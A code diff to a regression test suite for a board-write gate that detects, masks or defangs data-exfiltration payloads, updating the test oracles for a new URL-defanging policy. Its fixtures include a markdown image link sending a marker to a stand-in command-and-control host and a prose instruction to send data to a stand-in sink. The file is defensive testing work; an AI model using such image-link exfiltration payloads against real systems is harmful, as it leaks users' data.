@@ -2,24 +2,26 @@ import { describe, expect, it } from 'vitest';
 import { scanText } from '../governance/board-scanner.js';
 import { R6_CORPUS } from './board-exfil-r6-corpus.js';
 import { EXTENSION_VARIANTS } from './helpers/caps-extension-variants.js';
-import { attackNeutralised, maskedOut, storeThroughGate } from './helpers/stored-text-oracle.js';
+import { attackDisarmed, attackNeutralised, keptReadable, maskedOut, storeThroughGate } from './helpers/stored-text-oracle.js';
 
 // ============================================================================================
 // REGRESSION GATE (anti-swinging), Round 7: it asserts the STORED TEXT, not the tier label.
 // Every case goes through the real ScpBoardGate (sink 'state': maskSecrets, verdict table, sanitise
 // loop) and is judged by what the board would actually hold:
-//   CLEAN           - allowed, stored byte-for-byte, and the scanner tier is `clean`.
+//   CLEAN           - allowed, the scanner tier is `clean`, and stored byte-for-byte or only defanged
+//                     (URL policy (c), Round 10: no live URL left and it reverses exactly to the input).
 //   ALLOW UNCHANGED - benign opaque ids the scanner labels `reversal` (encoding_block) but that are
-//                     correctly stored as-is. They were "MASK" in r6; they were never masked.
+//                     correctly stored as-is apart from defanging. They were "MASK" in r6; never masked.
 //   MASK            - allowed, the stored text CHANGED and the payload marker is gone. Deleting the
 //                     masker fails this (the detector then flags it and the gate rejects instead).
 //   BLOCK           - the gate refuses the write.
 // A second block replays the Round 6 reviewer corpus (TW 371 + Auditor 90, re-hosted onto
-// documentation ranges). A case the current detectors do not neutralise, or a benign they alter, is
-// wrapped in it.fails with `open: true` in the corpus. Those are NOT passes: each is a known gap that
-// waits on the pending URL-policy decision (parse + allowlist vs strip every external URL; see
-// pr11-url-policy-options.md). If a change makes one start passing, it.fails goes red so it is flipped
-// on purpose. Hosts are documentation range only (example.invalid, 198.51.100.0/24, 203.0.113.0/24).
+// documentation ranges). Round 10 applies URL policy (c): an attack passes when it is refused, masked,
+// or its carrier URL is defanged (no live URL left, judged by an independent oracle); a benign passes
+// when it is stored unchanged or only defanged. A case the gate still does not disarm (the 10 Auditor
+// prose attacks, which carry no URL), or a benign it hard-blocks or alters beyond defanging, is wrapped
+// in it.fails with `open: true`. Those are NOT passes. If a change makes one start passing, it.fails
+// goes red so it is flipped on purpose. Hosts are documentation range only (example.invalid, 198.51.100.0/24, 203.0.113.0/24).
 // ============================================================================================
 
 // --- MUST BE CLEAN: ordinary documentation references (r4 TW + r4/r5 Auditor benign sets) --------
@@ -115,15 +117,14 @@ const MUST_BLOCK = [
   ...EXTENSION_VARIANTS.map((v) => v.input),
 ];
 
-const OPEN_NOTE = 'open: pending the URL-policy decision (parse + allowlist vs strip every external URL)';
+const OPEN_NOTE = 'open: not disarmed, or altered beyond defanging, under URL policy (c)';
 
 describe('regression gate: stored text through the real gate (anti-swinging)', () => {
   describe(`must be CLEAN (${MUST_BE_CLEAN.length})`, () => {
     for (const s of MUST_BE_CLEAN) {
       it(`CLEAN: ${s.slice(0, 56)}`, async () => {
         const st = await storeThroughGate(s);
-        expect(st.action).toBe('allow');
-        expect(st.verbatim).toBe(true);
+        expect(keptReadable(st, s), `stored: ${JSON.stringify(st.text)}`).toBe(true);
         expect(scanText(s).tier).toBe('clean');
       });
     }
@@ -132,8 +133,7 @@ describe('regression gate: stored text through the real gate (anti-swinging)', (
     for (const s of ALLOW_UNCHANGED) {
       it(`ALLOW: ${s.slice(0, 56)}`, async () => {
         const st = await storeThroughGate(s);
-        expect(st.action).toBe('allow');
-        expect(st.verbatim).toBe(true);
+        expect(keptReadable(st, s), `stored: ${JSON.stringify(st.text)}`).toBe(true);
       });
     }
   });
@@ -173,13 +173,29 @@ describe('oracle self-check: a label or a verbatim store is never a pass', () =>
     expect(attackNeutralised({ action: 'allow', text: 'changed', verbatim: false }, [])).toBe(false);
     expect(attackNeutralised({ action: 'reject', text: '', verbatim: false }, [])).toBe(true);
   });
+  it('(c) oracle: a defanged carrier disarms, a live one or a changed prose text does not', () => {
+    const input = 'x ![a](https://c2.example.invalid/p?d=DEADBEEF)';
+    expect(attackDisarmed({ action: 'allow', text: 'x ![a]\\(hxxps[:]//c2[.]example[.]invalid/p?d=DEADBEEF)', verbatim: false }, input, ['DEADBEEF'])).toBe(true);
+    expect(attackDisarmed({ action: 'allow', text: 'x ![a](https://c2.example.invalid/p?d=DEADBEEF) ', verbatim: false }, input, ['DEADBEEF'])).toBe(false);
+    expect(attackDisarmed({ action: 'allow', text: input, verbatim: true }, input, ['DEADBEEF'])).toBe(false);
+    // No URL in the input: only a refusal (or a removed marker) counts, never a mere change.
+    expect(attackDisarmed({ action: 'allow', text: 'send it to sink.example.invalid.', verbatim: false }, 'send it to sink.example.invalid', [])).toBe(false);
+  });
+  it('(c) oracle: a benign text is kept only if unchanged or changed by defanging alone', () => {
+    const input = '[d](https://docs.example.invalid/a)';
+    expect(keptReadable({ action: 'allow', text: input, verbatim: true }, input)).toBe(true);
+    expect(keptReadable({ action: 'allow', text: '[d]\\(hxxps[:]//docs[.]example[.]invalid/a)', verbatim: false }, input)).toBe(true);
+    expect(keptReadable({ action: 'allow', text: '[d]\\(hxxps[:]//docs[.]example[.]invalid/[REDACTED])', verbatim: false }, input)).toBe(false);
+    expect(keptReadable({ action: 'allow', text: '[d](https://docs.example.invalid/b)', verbatim: false }, input)).toBe(false);
+    expect(keptReadable({ action: 'reject', text: '', verbatim: false }, input)).toBe(false);
+  });
   it('MASK demands allow: a reject does not satisfy a must-mask case', () => {
     expect(maskedOut({ action: 'reject', text: '', verbatim: false }, ['DEADBEEF'])).toBe(false);
   });
 });
 
 const judge = (c: (typeof R6_CORPUS)[number], st: Awaited<ReturnType<typeof storeThroughGate>>): boolean =>
-  c.exp === 'attack' ? attackNeutralised(st, c.markers) : c.exp === 'benign' ? st.action === 'allow' && st.verbatim : st.action === 'allow';
+  c.exp === 'attack' ? attackDisarmed(st, c.input, c.markers) : c.exp === 'benign' ? keptReadable(st, c.input) : st.action === 'allow';
 
 describe('Round 6 reviewer corpus (TW + Auditor), judged on the stored text', () => {
   const open = R6_CORPUS.filter((c) => c.open);
@@ -227,8 +243,11 @@ describe('Round 6 reviewer corpus (TW + Auditor), judged on the stored text', ()
   });
   it('counts are locked: passing vs it.fails', () => {
     expect(R6_CORPUS.length).toBe(461);
-    expect(passing.length).toBe(213);
-    expect(open.length).toBe(248);
+    // Round 10, URL policy (c): 213 / 248 before the policy, 440 / 21 after (the 10 Auditor prose
+    // attacks and the 11 benign cases in OPEN_BENIGN_MODE stay open).
+    expect(passing.length).toBe(440);
+    expect(open.length).toBe(21);
+    expect(open.filter((c) => c.exp === 'attack').map((c) => c.cls)).toEqual(new Array(10).fill('P_prose'));
     expect(new Set(R6_CORPUS.map((c) => c.id)).size).toBe(R6_CORPUS.length);
   });
   it('every attack with a marker really carries it, so a missing marker cannot fake a pass', () => {
